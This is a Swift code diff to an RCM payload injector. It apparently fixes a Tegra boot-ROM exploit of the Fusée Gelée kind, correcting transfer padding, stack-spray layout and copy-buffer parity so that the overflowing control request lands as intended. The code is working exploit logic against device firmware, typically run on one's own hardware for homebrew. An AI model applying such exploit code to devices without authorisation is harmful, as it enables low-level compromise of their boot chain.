@@ -22,7 +22,6 @@ public enum RCM {
     private static let stackSprayStart: UInt32 = 0x40014E40
     private static let stackSprayEnd: UInt32 = 0x40017000
     private static let stackEnd: UInt32 = 0x40010000
-    private static let lowBuffer: UInt32 = 0x40005000
     private static let highBuffer: UInt32 = 0x40009000
     private static let maximum = 0x30298
 
@@ -88,18 +87,27 @@ public enum RCM {
             throw AppError.failed(iokit("Could not read the RCM handshake", krRead))
         }
 
+        // The boot ROM eats the first 680 bytes of the transfer (4-byte
+        // length header + zero padding) as an in-protocol header and
+        // does not copy them to IRAM. Memory writes start at offset 680
+        // with the intermezzo landing at RCM_PAYLOAD_ADDR itself, so the
+        // padding to PAYLOAD_START_ADDR is computed from the intermezzo
+        // length alone, not from the whole buffer so far.
         let intermezzo = Data(intermezzoBytes)
         var transfer = Data()
         transfer.append(contentsOf: withUnsafeBytes(of: UInt32(maximum).littleEndian, Array.init))
         transfer.append(Data(repeating: 0, count: 680 - transfer.count))
         transfer.append(intermezzo)
-        transfer.append(Data(repeating: 0, count: Int(payloadStart - payloadAddress) - transfer.count))
+        transfer.append(Data(repeating: 0, count: Int(payloadStart - payloadAddress) - intermezzo.count))
         let first = Int(stackSprayStart - payloadStart)
         transfer.append(payload.prefix(first))
         transfer.append(contentsOf: repeatBytes(payloadAddress, count: Int((stackSprayEnd - stackSprayStart) / 4)))
         transfer.append(payload.dropFirst(first))
-        let residue = transfer.count % 0x1000
-        if residue != 0 { transfer.append(Data(repeating: 0, count: 0x1000 - residue)) }
+        // Always pad to a 0x1000 boundary with at least one byte, as
+        // switcheroo and CrystalRCM do: if already aligned, this adds a
+        // whole chunk of zeros. The exploit relies on the exact number
+        // of 0x1000-byte chunks for the boot ROM's copy-buffer parity.
+        transfer.append(Data(repeating: 0, count: 0x1000 - (transfer.count % 0x1000)))
 
         var chunks = 0
         for offset in stride(from: 0, to: transfer.count, by: 0x1000) {
@@ -116,9 +124,20 @@ public enum RCM {
             chunks += 1
         }
 
-        // The chunk count's parity decides which boot-ROM copy buffer is active.
-        let currentBuffer = chunks.isMultiple(of: 2) ? lowBuffer : highBuffer
-        let length = Int(stackEnd - currentBuffer)
+        // Each 0x1000-byte chunk toggles the boot ROM's copy buffer; the
+        // first chunk lands in the high buffer. If chunks is even we're
+        // on the low one, so send one more zero chunk to flip back to
+        // high. The trigger then has a fixed wLength of 0x7000.
+        if chunks.isMultiple(of: 2) {
+            var zeros = [UInt8](repeating: 0, count: 0x1000)
+            let krPad = zeros.withUnsafeMutableBufferPointer { buf -> IOReturn in
+                intf.pointee!.pointee.WritePipeTO(intf, 2, buf.baseAddress, 0x1000, 1000, 1000)
+            }
+            guard krPad == kIOReturnSuccess else {
+                throw AppError.failed(iokit("Could not align to the high copy buffer", krPad))
+            }
+        }
+        let length = Int(stackEnd - highBuffer)
         var response = [UInt8](repeating: 0, count: length)
         let krTrigger: IOReturn = response.withUnsafeMutableBufferPointer { buf in
             var request = IOUSBDevRequestTO(
